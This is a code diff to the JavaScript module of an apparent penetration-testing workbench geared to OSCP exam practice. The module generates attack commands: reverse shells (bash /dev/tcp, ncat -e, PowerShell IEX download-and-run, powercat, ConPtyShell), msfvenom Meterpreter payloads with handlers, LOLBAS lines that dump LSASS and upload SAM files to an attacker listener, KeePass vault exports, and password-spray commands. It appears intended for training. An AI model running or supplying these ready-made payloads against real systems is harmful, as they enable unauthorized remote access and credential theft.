@@ -630,7 +630,7 @@
     {
       id: 'ncat-ssl', name: 'ncat (TLS)', os: 'linux', enc: ['b64'],
       tpl: 'ncat --ssl {{lhost}} {{lport}} -e /bin/bash',
-      note: 'Encrypted shell with ncat on both ends. Start the listener with: ncat --ssl -lvnp {{lport}}.',
+      note: 'Encrypted shell with ncat on both ends. Start the listener with: ncat --ssl -lvn {{lport}}.',
     },
     {
       id: 'python3', name: 'Python 3', os: 'linux', enc: ['b64'],
@@ -669,7 +669,7 @@
     },
     {
       id: 'ps-iex-download', name: 'PowerShell (download + IEX)', os: 'windows', enc: ['psenc'],
-      tpl: 'IEX(New-Object Net.WebClient).DownloadString("http://{{lhost}}:{{lport}}/shell.ps1")',
+      tpl: 'IEX(New-Object Net.WebClient).DownloadString("http://{{lhost}}:{{http_port}}/shell.ps1")',
       note: 'Fetches and runs a script you serve from Kali. Pair with a web server (python3 -m http.server {{lport}}) and your own shell.ps1, not a reverse-shell listener.',
     },
     {
@@ -684,12 +684,12 @@
     },
     {
       id: 'powercat', name: 'PowerShell (powercat)', os: 'windows', enc: ['psenc'],
-      tpl: 'IEX(New-Object System.Net.WebClient).DownloadString("http://{{lhost}}:8000/powercat.ps1");powercat -c {{lhost}} -p {{lport}} -e cmd',
-      note: 'Serve powercat.ps1 on port 8000 (from /usr/share/powershell-empire/ or Kali). Very reliable when raw socket scripts get flagged.',
+      tpl: 'IEX(New-Object System.Net.WebClient).DownloadString("http://{{lhost}}:{{http_port}}/powercat.ps1");powercat -c {{lhost}} -p {{lport}} -e cmd',
+      note: 'Serve powercat.ps1 from ~/.obol/arsenal/www on your active HTTP staging port (from /usr/share/powershell-empire/ or Kali). Very reliable when raw socket scripts get flagged.',
     },
     {
       id: 'conpty', name: 'Windows ConPTY (Interactive)', os: 'windows', enc: ['psenc'],
-      tpl: 'IEX(IWR http://{{lhost}}:8000/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell {{lhost}} {{lport}}',
+      tpl: 'IEX(IWR http://{{lhost}}:{{http_port}}/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell {{lhost}} {{lport}}',
       note: 'Upgrades a Windows reverse shell to a full interactive console with tab-completion and arrow keys. Catch with: stty raw -echo; (stty size; cat) | nc -lvnp {{lport}}',
     },
   ];
@@ -720,7 +720,9 @@
     { re: /^\$krb5pa\$17\$/i, c: [hc('Kerberos pre-auth (AES128, PA-ENC-TIMESTAMP)', 19800, 'krb5pa-sha1', 'AES128 pre-auth (etype 17). Offline wordlist crack.')] },
     { re: /^\$krb5pa\$18\$/i, c: [hc('Kerberos pre-auth (AES256, PA-ENC-TIMESTAMP)', 19900, 'krb5pa-sha1', 'AES256 pre-auth (etype 18). Offline wordlist crack.')] },
     { re: /^\$krb5pa\$/i, c: [hc('Kerberos pre-auth (PA-ENC-TIMESTAMP)', 7500, 'krb5pa-md5', 'From sniffed pre-auth. The etype (second field) sets the mode: 23 RC4 is 7500, 17/18 AES are 19800/19900.')] },
-    { re: /^0x0100[0-9a-f]+$/i, c: [hc('MSSQL 2000', 131, 'mssql', 'Legacy SQL Server hash.')] },
+    { re: /^(?:[^:\s]+:)?\$sntp-ms\$/i, c: [hc('MS-SNTP Timeroast ($sntp-ms$)', 31300, 'timeroast', 'Machine or trust account hash from MS-SNTP Timeroasting.')] },
+    { re: /^0x0100[0-9a-f]{48}$/i, c: [hc('MSSQL 2005 / 2008', 132, 'mssql05', 'SQL Server 2005/2008 SHA-1 salted hash (54 chars).')] },
+    { re: /^0x0100[0-9a-f]+$/i, c: [hc('MSSQL 2000', 131, 'mssql', 'Legacy SQL Server hash.'), hc('MSSQL 2005 / 2008', 132, 'mssql05', 'SQL Server 2005/2008 hash.')] },
     { re: /^0x0200[0-9a-f]+$/i, c: [hc('MSSQL 2012 / 2014+', 1731, 'mssql12', 'Modern SQL Server hash (SHA-512 based).')] },
     { re: /^\*[A-F0-9]{40}$/i, c: [hc('MySQL 4.1+ (SHA1(SHA1(pw)))', 300, 'mysql-sha1', 'The leading * marks it. Unsalted, fast.')] },
     { re: /^[^:\s]+::[^:]*:[0-9a-f]{16}:[0-9a-f]{32}:[0-9a-f]+$/i, c: [hc('NetNTLMv2 (Responder / relay capture)', 5600, 'netntlmv2', 'Captured off the wire by Responder or an SMB relay. Crack it offline, or relay it live instead.')] },
@@ -859,24 +861,102 @@
     return null;
   };
 
-  // Substitute {{lhost}}/{{lport}} in a template. Missing values stay visible as the token so the gap
-  // is obvious rather than silently producing a broken command.
+  function _wbPreview() {
+    var pe = (OBOL.command && OBOL.command.PREVIEW_EXAMPLES) || {};
+    return {
+      lhost: pe.lhost || '198.51.100.5',
+      target: pe.target || '192.0.2.10',
+      domain: pe.domain || 'example.internal',
+      user: pe.user || 'svc_sql',
+      password: pe.password || '<password>',
+      nthash: pe.nthash || '8846f7eaee8fb117ad06bdd830b7586c'
+    };
+  }
+
+  function _wbSudo(port) {
+    var n = parseInt(String(port == null ? '' : port), 10);
+    return (!isNaN(n) && n > 0 && n < 1024) ? 'sudo ' : '';
+  }
+
+  function _wbActiveEng(vals) {
+    if (vals && vals.engagement) return vals.engagement;
+    if (OBOL.bind && OBOL.bind.state && OBOL.bind.state().manual) return null;
+    return (OBOL.store && OBOL.store.active && OBOL.store.active()) || null;
+  }
+
+  function _wbLport(vals) {
+    if (vals && vals.lport != null && String(vals.lport).trim() !== '') return String(vals.lport).trim();
+    var eng = _wbActiveEng(vals);
+    var facts = (vals && vals.facts) || (eng && OBOL.store && OBOL.store.factSet ? OBOL.store.factSet() : null);
+    if (OBOL.ports && OBOL.ports.resolveLport) {
+      return String(OBOL.ports.resolveLport(eng, facts).port);
+    }
+    return (OBOL.ports && OBOL.ports.DEFAULT_LPORT) || '443';
+  }
+
+  function _wbHttpPort(vals) {
+    if (vals && vals.httpPort != null && String(vals.httpPort).trim() !== '') return String(vals.httpPort).trim();
+    if (vals && vals.port != null && String(vals.port).trim() !== '') return String(vals.port).trim();
+    var eng = _wbActiveEng(vals);
+    var facts = (vals && vals.facts) || (eng && OBOL.store && OBOL.store.factSet ? OBOL.store.factSet() : null);
+    if (OBOL.ports && OBOL.ports.resolveStagingPort) {
+      return String(OBOL.ports.resolveStagingPort(eng, facts, {
+        target: (vals && (vals.targetIp || vals.target)) || (eng && eng.params && eng.params.target),
+        servesArsenal: !vals || vals.servesArsenal !== false
+      }).port);
+    }
+    return (OBOL.ports && OBOL.ports.DEFAULT_HTTP_PORT) || '80';
+  }
+
+  function _wbHttpBase(targetOrUrl) {
+    var raw = String(targetOrUrl || '').trim();
+    if (!raw) return 'http://' + _wbPreview().target;
+    if (/^https?:\/\//i.test(raw)) return raw.replace(/\/+$/, '');
+    return 'http://' + raw.replace(/\/+$/, '');
+  }
+
+  function _wbBareHost(targetOrUrl) {
+    var raw = String(targetOrUrl || '').trim();
+    if (!raw) return _wbPreview().target;
+    return raw.replace(/^https?:\/\//i, '').replace(/\/.*$/, '').replace(/:\d+$/, '') || _wbPreview().target;
+  }
+
+  // Substitute {{lhost}}/{{lport}}/{{http_port}}/{{target}} using bound values or PREVIEW_EXAMPLES + OBOL.ports.
   W.fill = function (tpl, vals) {
     vals = vals || {};
-    var lhost = (vals.lhost != null && vals.lhost !== '') ? vals.lhost : '{{lhost}}';
-    var lport = (vals.lport != null && vals.lport !== '') ? vals.lport : '{{lport}}';
-    return String(tpl == null ? '' : tpl).split('{{lhost}}').join(lhost).split('{{lport}}').join(lport);
+    var pe = _wbPreview();
+    var eng = _wbActiveEng(vals);
+    var ep = (eng && eng.params) || {};
+    var lhost = (vals.lhost != null && String(vals.lhost).trim() !== '')
+      ? String(vals.lhost).trim()
+      : (ep.lhost ? String(ep.lhost).trim() : pe.lhost);
+    var lport = _wbLport(vals);
+    var httpPort = _wbHttpPort(vals);
+    var target = (vals.target != null && String(vals.target).trim() !== '')
+      ? String(vals.target).trim()
+      : ((ep.target || (eng && eng.activeTarget)) ? String(ep.target || eng.activeTarget).trim() : pe.target);
+    return String(tpl == null ? '' : tpl)
+      .split('{{lhost}}').join(lhost)
+      .split('{{lport}}').join(lport)
+      .split('{{http_port}}').join(httpPort)
+      .split('{{httpPort}}').join(httpPort)
+      .split('{{target}}').join(target);
   };
 
-  // The listener that catches a given reverse shell. ncat/socat carry their own above; everything else
-  // is a plain netcat listener on the chosen port.
+  // The listener that catches a given reverse shell, honoring < 1024 sudo and OBOL.ports defaults.
   W.listenerFor = function (entry, vals) {
-    var lport = (vals && vals.lport != null && vals.lport !== '') ? vals.lport : '{{lport}}';
-    if (!entry) return 'nc -lvnp ' + lport;
-    if (entry.id === 'ncat-ssl') return 'ncat --ssl -lvnp ' + lport;
-    if (entry.id === 'socat') return 'socat file:`tty`,raw,echo=0 TCP-LISTEN:' + lport;
-    if (entry.id === 'ps-iex-download') return 'python3 -m http.server ' + lport;
-    return 'nc -lvnp ' + lport;
+    var lport = _wbLport(vals);
+    var sudo = _wbSudo(lport);
+    var eid = typeof entry === 'string' ? entry : (entry && entry.id);
+    if (!eid) return sudo + 'nc -lvnp ' + lport;
+    if (eid === 'ncat-ssl' || eid === 'openssl' || eid === 'openssl-sh') return sudo + 'ncat --ssl -lvn ' + lport;
+    if (eid === 'socat') return sudo + 'socat file:`tty`,raw,echo=0 TCP-LISTEN:' + lport;
+    if (eid === 'ps-iex-download') {
+      var hp = _wbHttpPort(vals);
+      var serveDir = (vals && vals.serveDir) || '~/.obol/arsenal/www';
+      return _wbSudo(hp) + 'python3 -m http.server ' + hp + ' --directory ' + serveDir;
+    }
+    return sudo + 'nc -lvnp ' + lport;
   };
 
   // ── wordlist picker ─────────────────────────────────────────────────────────────────────────
@@ -939,16 +1019,18 @@
   // A sample command for a task + wordlist, filled with the target when there is one. Presentation only:
   // these are learning scaffolds, not pack commands.
   W.wordlistCmd = function (task, path, target, ext) {
-    var tgt = target || '<target>';
+    var pe = _wbPreview();
+    var base = _wbHttpBase(target || pe.target);
+    var host = _wbBareHost(target || pe.target);
     switch (task) {
-      case 'dirs': return 'gobuster dir -u http://' + tgt + '/ -w ' + path + (ext ? ' -x ' + ext : '') + ' -t 40';
-      case 'files': return 'ffuf -u http://' + tgt + '/FUZZ -w ' + path + (ext ? ' -e ' + ext : '');
-      case 'subdomains': return 'ffuf -u http://' + tgt + '/ -H "Host: FUZZ.' + tgt + '" -w ' + path + ' -fs 0';
-      case 'users': return "nxc smb " + tgt + " -u " + path + " -p '' --continue-on-success";
-      case 'passwords': return "nxc smb " + tgt + " -u bob -p " + path + " --continue-on-success";
-      case 'params': return 'ffuf -u "http://' + tgt + '/page?FUZZ=1" -w ' + path + ' -fs 0';
-      case 'lfi': return 'ffuf -u "http://' + tgt + '/index.php?page=FUZZ" -w ' + path + ' -fr "could not"';
-      case 'api': return 'ffuf -u http://' + tgt + '/api/FUZZ -w ' + path;
+      case 'dirs': return 'gobuster dir -u ' + base + '/ -w ' + path + (ext ? ' -x ' + ext : '') + ' -t 40';
+      case 'files': return 'ffuf -u ' + base + '/FUZZ -w ' + path + (ext ? ' -e ' + ext : '');
+      case 'subdomains': return 'ffuf -u ' + base + '/ -H "Host: FUZZ.' + host + '" -w ' + path + ' -fs 0';
+      case 'users': return "nxc smb " + host + " -u " + path + " -p '' --continue-on-success";
+      case 'passwords': return "nxc smb " + host + " -u " + pe.user + " -p " + path + " --continue-on-success";
+      case 'params': return 'ffuf -u "' + base + '/page?FUZZ=1" -w ' + path + ' -fs 0';
+      case 'lfi': return 'ffuf -u "' + base + '/index.php?page=FUZZ" -w ' + path + ' -fr "could not"';
+      case 'api': return 'ffuf -u ' + base + '/api/FUZZ -w ' + path;
       default: return path;
     }
   };
@@ -1326,7 +1408,7 @@
       note: 'Gives a true interactive Windows console with tab-completion and arrow keys.',
       steps: [
         { locus: 'kali$', note: '1. Start raw ConPTY listener on Kali', label: '1. Start raw ConPTY listener on Kali', cmd: 'stty raw -echo; (stty size; cat) | nc -lvnp {{lport}}' },
-        { locus: 'PS C:\\>', note: '2. Invoke ConPtyShell on Windows Target', label: '2. Invoke ConPtyShell on Windows Target', cmd: 'IEX(IWR http://{{lhost}}:8000/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell {{lhost}} {{lport}}' },
+        { locus: 'PS C:\\>', note: '2. Invoke ConPtyShell on Windows Target', label: '2. Invoke ConPtyShell on Windows Target', cmd: 'IEX(IWR http://{{lhost}}:{{http_port}}/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell {{lhost}} {{lport}}' },
       ]
     },
   ];
@@ -1353,27 +1435,37 @@
     { id: 'web-war', label: 'Tomcat WAR Archive', os: 'linux', ext: 'shell.war', payload: 'java/jsp_shell_reverse_tcp', fmt: 'war',
       note: 'Deploy via Tomcat /manager/html or /manager/text and request /shell/.',
       runTpl: 'curl -fsSL http://{{target}}:8080/shell/' },
+    { id: 'linux-meterpreter', label: 'Linux x64 Meterpreter ELF [OSCP+ 1-Target Restriction]', os: 'linux', ext: 'met.elf', payload: 'linux/x64/meterpreter/reverse_tcp', fmt: 'elf',
+      meterpreter: true,
+      note: 'OSCP+ 1-Target Metasploit Restriction: uses multi/handler and consumes your single-target Metasploit exam allowance.',
+      runTpl: 'chmod +x /dev/shm/met.elf && /dev/shm/met.elf' },
+    { id: 'win-meterpreter', label: 'Windows x64 Meterpreter EXE [OSCP+ 1-Target Restriction]', os: 'windows', ext: 'met.exe', payload: 'windows/x64/meterpreter/reverse_tcp', fmt: 'exe',
+      meterpreter: true,
+      note: 'OSCP+ 1-Target Metasploit Restriction: uses multi/handler and consumes your single-target Metasploit exam allowance.',
+      runTpl: 'C:\\Windows\\Temp\\met.exe' },
   ];
 
   W.buildMsfvenom = function (recipeId, lhostOrVals, lportArg) {
-    var lhost = '{{lhost}}', lport = '{{lport}}', target = '{{target}}';
-    if (lhostOrVals && typeof lhostOrVals === 'object') {
-      lhost = lhostOrVals.lhost || '{{lhost}}';
-      lport = lhostOrVals.lport || '{{lport}}';
-      target = lhostOrVals.target || '{{target}}';
-    } else {
-      if (lhostOrVals) lhost = String(lhostOrVals);
-      if (lportArg) lport = String(lportArg);
-    }
+    var pe = _wbPreview();
+    var vals = (lhostOrVals && typeof lhostOrVals === 'object') ? lhostOrVals : { lhost: lhostOrVals, lport: lportArg };
+    var lhost = (vals.lhost != null && String(vals.lhost).trim() !== '') ? String(vals.lhost).trim() : pe.lhost;
+    var lport = _wbLport(vals);
+    var target = (vals.target != null && String(vals.target).trim() !== '') ? String(vals.target).trim() : pe.target;
     var r = W.MSFVENOM_RECIPES.filter(function (x) { return x.id === recipeId; })[0] || W.MSFVENOM_RECIPES[0];
+    var isMeterpreter = Boolean(r.meterpreter || /meterpreter/i.test(String(r.payload || '')));
     var gen = 'msfvenom -p ' + r.payload + ' LHOST=' + lhost + ' LPORT=' + lport + ' -f ' + r.fmt + ' -o ' + r.ext;
-    var listener = (r.os === 'windows' ? 'rlwrap -cAr ' : '') + 'nc -lvnp ' + lport;
+    var listener = isMeterpreter
+      ? (_wbSudo(lport) + 'msfconsole -q -x "use exploit/multi/handler; set PAYLOAD ' + r.payload + '; set LHOST ' + lhost + '; set LPORT ' + lport + '; run"')
+      : (_wbSudo(lport) + (r.os === 'windows' ? 'rlwrap -cAr ' : '') + 'nc -lvnp ' + lport);
     var runCmd = String(r.runTpl || '').replace(/\{\{lhost\}\}/g, lhost).replace(/\{\{lport\}\}/g, lport).replace(/\{\{target\}\}/g, target);
     var note = String(r.note || '').replace(/\{\{lhost\}\}/g, lhost).replace(/\{\{lport\}\}/g, lport);
     return {
       id: r.id, label: r.label, note: note,
       generate: gen, listener: listener, run: runCmd,
-      recipe: r, genCmd: gen, listenerCmd: listener, runCmd: runCmd
+      recipe: r, genCmd: gen, listenerCmd: listener, runCmd: runCmd,
+      examRestricted: isMeterpreter,
+      examBadge: isMeterpreter ? 'OSCP+ 1-Target Metasploit Restriction' : '',
+      examWarning: isMeterpreter ? 'Meterpreter and multi/handler consume your 1-target Metasploit exam allowance on OSCP+. Stageless shell_reverse_tcp payloads caught with nc are unlimited.' : ''
     };
   };
 
@@ -1411,7 +1503,7 @@
       badge: 'Linux Shell Wrapper',
       title: '1. Linux Command Breaking on Bad Chars (|, &, >, Quotes)',
       when: 'Use when your Linux command or reverse shell works locally, but fails inside a web parameter, curl request, cron job, or RCE field because pipes, redirects, or quotes get mangled.',
-      sample: 'bash -i >& /dev/tcp/10.10.14.2/4444 0>&1'
+      sample: 'bash -i >& /dev/tcp/198.51.100.5/443 0>&1'
     },
     {
       id: 'win-psenc',
@@ -1419,7 +1511,7 @@
       badge: 'Windows PowerShell',
       title: '2. Windows PowerShell -EncodedCommand (UTF-16LE)',
       when: 'Use when running PowerShell from cmd.exe, a web shell, xp_cmdshell, or a scheduled task where quotes, $, or & break execution.',
-      sample: 'IEX(New-Object Net.WebClient).DownloadString("http://10.10.14.2:8000/shell.ps1")'
+      sample: 'IEX(New-Object Net.WebClient).DownloadString("http://198.51.100.5:80/shell.ps1")'
     },
     {
       id: 'space-slash',
@@ -1517,6 +1609,16 @@
     { id: 'pdf2john', tool: 'pdf2john', file: 'confidential.pdf', label: 'Encrypted PDF (.pdf)', cmd: 'pdf2john confidential.pdf > pdf.hash', extractCmd: 'pdf2john confidential.pdf > pdf.hash', mode: 10500, john: 'PDF', note: 'Extracts owner/user password hash from a protected PDF.' },
   ];
 
+  W.keepassInspectCmds = function (dbFile, keyFile) {
+    var db = dbFile || 'Database.kdbx';
+    var kf = keyFile ? (' -k ' + keyFile) : '';
+    return [
+      { locus: 'kali$', label: 'List vault entries recursively', cmd: 'keepassxc-cli ls -R' + kf + ' ' + db },
+      { locus: 'kali$', label: 'Show cleartext entry attributes', cmd: 'keepassxc-cli show -s -a Password' + kf + ' ' + db + ' "<EntryPath>"' },
+      { locus: 'kali$', label: 'Export vault to XML (with optional -k keyfile)', cmd: 'keepassxc-cli export -f xml -k <keyfile> ' + db }
+    ];
+  };
+
   W.crackPipelineCmds = function (candOrMode, johnOrClean, cleanOrOpts, userArg) {
     var mode = null, john = null, cleanedHash = '', hf = 'hash.txt', wl = '/usr/share/wordlists/rockyou.txt', user = '';
     if (candOrMode && typeof candOrMode === 'object') {
@@ -1555,7 +1657,7 @@
   // ── Windows LOLBAS (Living Off The Land Binaries & Scripts) ─────────────────────────────────
   var _LOLBAS_LIST = [
     { key: 'certutil', bin: 'certutil.exe', url: 'https://lolbas-project.github.io/lolbas/Binaries/Certutil/', fns: {
-      'Download': [{ description: 'Download payload over HTTP without PowerShell.', code: 'certutil.exe -urlcache -split -f http://{{lhost}}:8000/nc64.exe C:\\Windows\\Temp\\nc64.exe' }],
+      'Download': [{ description: 'Download payload over HTTP without PowerShell.', code: 'certutil.exe -urlcache -split -f http://{{lhost}}:{{http_port}}/nc64.exe C:\\Windows\\Temp\\nc64.exe' }],
       'Encode / Decode': [
         { description: 'Base64-encode a local file for copy-paste exfiltration.', code: 'certutil.exe -encode C:\\Windows\\Repair\\SAM C:\\Windows\\Temp\\sam.b64' },
         { description: 'Decode a base64 payload staged on target.', code: 'certutil.exe -decode C:\\Windows\\Temp\\payload.b64 C:\\Windows\\Temp\\payload.exe' }
@@ -1563,8 +1665,8 @@
     }},
     { key: 'powershell', bin: 'powershell.exe', url: 'https://lolbas-project.github.io/lolbas/', fns: {
       'Download': [
-        { description: 'Download a file to disk with Invoke-WebRequest.', code: 'powershell -nop -c "iwr -Uri http://{{lhost}}:8000/winPEASx64.exe -OutFile C:\\Windows\\Temp\\winPEASx64.exe -UseBasicParsing"' },
-        { description: 'Fileless in-memory execution via WebClient DownloadString.', code: 'powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString(\'http://{{lhost}}:8000/shell.ps1\')"' }
+        { description: 'Download a file to disk with Invoke-WebRequest.', code: 'powershell -nop -c "iwr -Uri http://{{lhost}}:{{http_port}}/winPEASx64.exe -OutFile C:\\Windows\\Temp\\winPEASx64.exe -UseBasicParsing"' },
+        { description: 'Fileless in-memory execution via WebClient DownloadString.', code: 'powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString(\'http://{{lhost}}:{{http_port}}/shell.ps1\')"' }
       ],
       'Privilege Escalation': [
         { description: 'Read PowerShell command history across all users.', code: 'type C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt' }
@@ -1575,12 +1677,12 @@
       'Credentials': [{ description: 'Dump LSASS memory without procdump using comsvcs.dll (requires SeDebugPrivilege / Admin).', code: 'rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump <LSASS_PID> C:\\Windows\\Temp\\lsass.dmp full' }]
     }},
     { key: 'regsvr32', bin: 'regsvr32.exe', url: 'https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/', fns: {
-      'Execute': [{ description: 'Silently register/execute a staged DLL.', code: 'regsvr32.exe /s /n /u /i:http://{{lhost}}:8000/payload.sct scrobj.dll' }]
+      'Execute': [{ description: 'Silently register/execute a staged DLL.', code: 'regsvr32.exe /s /n /u /i:http://{{lhost}}:{{http_port}}/payload.sct scrobj.dll' }]
     }},
     { key: 'msiexec', bin: 'msiexec.exe', url: 'https://lolbas-project.github.io/lolbas/Binaries/Msiexec/', fns: {
       'Privilege Escalation': [
         { description: 'Install a malicious MSI silently (escalates to SYSTEM when AlwaysInstallElevated is 0x1).', code: 'msiexec.exe /quiet /qn /i C:\\Windows\\Temp\\setup.msi' },
-        { description: 'Execute an MSI directly from a remote HTTP server.', code: 'msiexec.exe /q /i http://{{lhost}}:8000/setup.msi' }
+        { description: 'Execute an MSI directly from a remote HTTP server.', code: 'msiexec.exe /q /i http://{{lhost}}:{{http_port}}/setup.msi' }
       ]
     }},
     { key: 'cmdkey', bin: 'cmdkey.exe', url: 'https://lolbas-project.github.io/lolbas/', fns: {
@@ -1602,8 +1704,8 @@
       'Privilege Escalation': [{ description: 'Grant full control on a service binary or config after taking ownership.', code: 'icacls "C:\\Program Files\\VulnSvc\\svc.exe" /grant Everyone:F' }]
     }},
     { key: 'curl', bin: 'curl.exe', url: 'https://lolbas-project.github.io/lolbas/Binaries/Curl/', fns: {
-      'Download': [{ description: 'Built into Windows 10 (1803+) and Server 2019+: fast HTTP file download.', code: 'curl.exe -s http://{{lhost}}:8000/nc64.exe -o C:\\Windows\\Temp\\nc64.exe' }],
-      'Upload': [{ description: 'Exfiltrate a file back to a Kali HTTP listener.', code: 'curl.exe -X POST http://{{lhost}}:8000/upload -F "files=@C:\\Windows\\Temp\\sam.save"' }]
+      'Download': [{ description: 'Built into Windows 10 (1803+) and Server 2019+: fast HTTP file download.', code: 'curl.exe -s http://{{lhost}}:{{http_port}}/nc64.exe -o C:\\Windows\\Temp\\nc64.exe' }],
+      'Upload': [{ description: 'Exfiltrate a file back to a Kali HTTP listener.', code: 'curl.exe -X POST http://{{lhost}}:{{http_port}}/upload -F "files=@C:\\Windows\\Temp\\sam.save"' }]
     }}
   ];
   _LOLBAS_LIST.forEach(function (item) { _LOLBAS_LIST[item.key] = item; });
@@ -1614,52 +1716,56 @@
     var opts = (toolOrOpts && typeof toolOrOpts === 'object') ? toolOrOpts : {
       tool: toolOrOpts, task: taskArg, target: targetArg, path: pathArg, ext: extArg
     };
+    var pe = _wbPreview();
     var task = opts.task || 'dirs';
     var tool = opts.tool || (task === 'dirs' ? 'gobuster' : 'ffuf');
     var path = opts.path || '/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt';
-    var tgt = opts.target || '<target>';
-    var dom = opts.domain || 'acme.internal';
-    var usr = opts.user || 'bob';
+    var base = _wbHttpBase(opts.url || opts.target || pe.target);
+    var host = _wbBareHost(opts.target || opts.url || pe.target);
+    var dc = opts.dcIp || host;
+    var dom = opts.adDomain || opts.domain || pe.domain;
+    var usr = opts.user || pe.user;
+    var pass = opts.password || pe.password;
     var ext = opts.ext ? String(opts.ext).replace(/^\./, '') : '';
     var dotExt = ext ? ('.' + ext.split(',').map(function (e) { return e.trim().replace(/^\./, ''); }).join(',.')) : '';
     if (task === 'users') {
-      if (tool === 'kerbrute') return 'kerbrute userenum -d ' + dom + ' --dc ' + tgt + ' ' + path;
-      if (tool === 'hydra') return "hydra -L " + path + " -p 'Autumn2026!' ssh://" + tgt;
-      if (tool === 'ffuf') return 'ffuf -u http://' + tgt + '/login -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=FUZZ&password=Password123!" -w ' + path + ' -fs 0';
-      return "nxc smb " + tgt + " -u " + path + " -p '' --continue-on-success";
+      if (tool === 'kerbrute') return 'kerbrute userenum -d ' + dom + ' --dc ' + dc + ' ' + path;
+      if (tool === 'hydra') return "hydra -L " + path + " -p '" + String(pass).replace(/'/g, "'\\''") + "' ssh://" + host;
+      if (tool === 'ffuf') return 'ffuf -u ' + base + '/login -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=FUZZ&password=Password123!" -w ' + path + ' -fs 0';
+      return "nxc smb " + host + " -u " + path + " -p '' --continue-on-success";
     }
     if (task === 'passwords') {
       if (tool === 'hashcat') return 'hashcat -m 1000 hashes.txt ' + path + ' -r /usr/share/hashcat/rules/best64.rule -O';
       if (tool === 'john') return 'john --wordlist=' + path + ' --rules hashes.txt';
-      if (tool === 'hydra') return 'hydra -l ' + usr + ' -P ' + path + ' ssh://' + tgt;
-      if (tool === 'ffuf') return 'ffuf -u http://' + tgt + '/login -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=' + usr + '&password=FUZZ" -w ' + path + ' -fc 200';
-      return 'nxc smb ' + tgt + ' -u ' + usr + ' -p ' + path + ' --continue-on-success';
+      if (tool === 'hydra') return 'hydra -l ' + usr + ' -P ' + path + ' ssh://' + host;
+      if (tool === 'ffuf') return 'ffuf -u ' + base + '/login -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=' + usr + '&password=FUZZ" -w ' + path + ' -fc 200';
+      return 'nxc smb ' + host + ' -u ' + usr + ' -p ' + path + (opts.realm === 'local' ? ' --local-auth' : '') + ' --continue-on-success';
     }
     if (task === 'lfi') {
-      if (tool === 'wfuzz') return 'wfuzz -c -z file,' + path + ' --hc 404 "http://' + tgt + '/index.php?page=FUZZ"';
-      if (tool === 'feroxbuster') return 'feroxbuster -u "http://' + tgt + '/index.php?page=FUZZ" -w ' + path + ' --no-state -t 40';
-      return W.wordlistCmd(task, path, tgt, ext);
+      if (tool === 'wfuzz') return 'wfuzz -c -z file,' + path + ' --hc 404 "' + base + '/index.php?page=FUZZ"';
+      if (tool === 'feroxbuster') return 'feroxbuster -u "' + base + '/index.php?page=FUZZ" -w ' + path + ' --no-state -t 40';
+      return W.wordlistCmd(task, path, base, ext);
     }
     if (task === 'params') {
-      if (tool === 'arjun') return 'arjun -u http://' + tgt + '/index.php -w ' + path;
-      if (tool === 'wfuzz') return 'wfuzz -c -z file,' + path + ' -- hc 404,400 "http://' + tgt + '/index.php?FUZZ=test"'.replace('-- hc', '--hc');
-      return W.wordlistCmd(task, path, tgt, ext);
+      if (tool === 'arjun') return 'arjun -u ' + base + '/index.php -w ' + path;
+      if (tool === 'wfuzz') return 'wfuzz -c -z file,' + path + ' --hc 404,400 "' + base + '/index.php?FUZZ=test"';
+      return W.wordlistCmd(task, path, base, ext);
     }
+    if (tool === 'gobuster' && task === 'subdomains') return 'gobuster vhost -u ' + base + '/ -w ' + path + ' --append-domain -t 40';
     if (task === 'subdomains') {
-      if (tool === 'gobuster') return 'gobuster vhost -u http://' + tgt + '/ -w ' + path + ' --append-domain -t 40';
-      if (tool === 'wfuzz') return 'wfuzz -c -w ' + path + ' -H "Host: FUZZ.' + tgt + '" --hc 400,404 http://' + tgt + '/';
-      return 'ffuf -u http://' + tgt + '/ -H "Host: FUZZ.' + tgt + '" -w ' + path + ' -fs 0';
+      if (tool === 'wfuzz') return 'wfuzz -c -w ' + path + ' -H "Host: FUZZ.' + host + '" --hc 400,404 ' + base + '/';
+      return 'ffuf -u ' + base + '/ -H "Host: FUZZ.' + host + '" -w ' + path + ' -fs 0';
     }
     if (tool === 'ffuf') {
-      return 'ffuf -u http://' + tgt + '/FUZZ -w ' + path + (dotExt ? (' -e ' + dotExt) : '') + ' -mc 200,204,301,302,307,401,403 -t 40';
+      return 'ffuf -u ' + base + '/FUZZ -w ' + path + (dotExt ? (' -e ' + dotExt) : '') + ' -mc 200,204,301,302,307,401,403 -t 40';
     }
     if (tool === 'feroxbuster') {
-      return 'feroxbuster -u http://' + tgt + '/ -w ' + path + (ext ? (' -x ' + ext) : '') + ' --no-state -t 40';
+      return 'feroxbuster -u ' + base + '/ -w ' + path + (ext ? (' -x ' + ext) : '') + ' --no-state -t 40';
     }
     if (tool === 'dirsearch') {
-      return 'dirsearch -u http://' + tgt + '/ -w ' + path + (ext ? (' -e ' + ext) : '');
+      return 'dirsearch -u ' + base + '/ -w ' + path + (ext ? (' -e ' + ext) : '');
     }
-    return W.wordlistCmd(task, path, tgt, ext);
+    return W.wordlistCmd(task, path, base, ext);
   };
 
   W.CUSTOM_WORDLIST_CMDS = [
@@ -1733,18 +1839,24 @@
   // ── Spray Planner Command Generator ─────────────────────────────────────────────────────────
   W.sprayCommands = function (opts) {
     opts = opts || {};
-    var target = opts.target || '{{target}}';
-    var domain = opts.domain || '{{domain}}';
-    var pass = opts.password || 'Autumn2026!';
+    var pe = _wbPreview();
+    var target = _wbBareHost(opts.target || pe.target);
+    var dc = opts.dcIp || target;
+    var domain = opts.adDomain || opts.domain || pe.domain;
+    var isLocal = opts.realm === 'local';
+    var domFlag = isLocal ? '--local-auth' : ('-d ' + domain);
